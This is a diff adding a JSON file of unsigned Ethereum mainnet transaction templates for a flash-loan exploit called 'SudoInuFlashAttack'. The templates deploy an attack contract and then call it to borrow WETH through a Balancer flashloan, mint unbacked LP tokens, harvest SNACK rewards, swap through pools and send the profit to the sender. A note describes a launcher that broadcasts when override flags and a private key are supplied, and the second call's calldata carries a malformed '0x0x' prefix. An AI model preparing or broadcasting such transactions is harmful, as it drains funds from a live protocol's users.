@@ -1,0 +1,28 @@
+{
+ "chain_id": 1,
+ "network": "Ethereum mainnet",
+ "note": "Unsigned templates only; no keys. Preferred launcher ../run.sh (dry-run default; broadcast requires CONFIRM_BROADCAST=YES + CONFIRM_NO_GO_OVERRIDE=YES + PRIVATE_KEY from env). NO-GO: net ~$0.10 << $5; max exit liquidity cap $4.73 < $5 at current ETH price.",
+ "expected_state_pin": 26739841,
+ "txs": [
+  {
+   "step": "1_deploy_SudoInuFlashAttack",
+   "from": "<SENDER>",
+   "to": null,
+   "data": "0x",
+   "value": "0x0",
+   "chainId": 1,
+   "gas": "0x1a0000",
+   "note": "Contract creation; owner=msg.sender. Initcode from broadcast build."
+  },
+  {
+   "step": "2_start_zero_fee_balancer_flashloan_exploit",
+   "from": "<SENDER>",
+   "to": "<DEPLOYED_CONTRACT>",
+   "data": "0x0x8fb4b57300000000000000000000000000000000000000000000000017979cfe362a00000000000000000000000000000000000000000000000000000000000000002198",
+   "value": "0x0",
+   "chainId": 1,
+   "gas": "0x110000",
+   "note": "Calls start(1.70 ether, 8600); Balancer V2 flashloans 1.70 WETH fee 0, unwraps, mints unbacked LP, massUpdates all pools, harvests SNACK, swaps 86%/14% through SNACK/WETH and XMON/SNACK->XMON/WETH, repays WETH and sends profit WETH to sender."
+  }
+ ]
+}
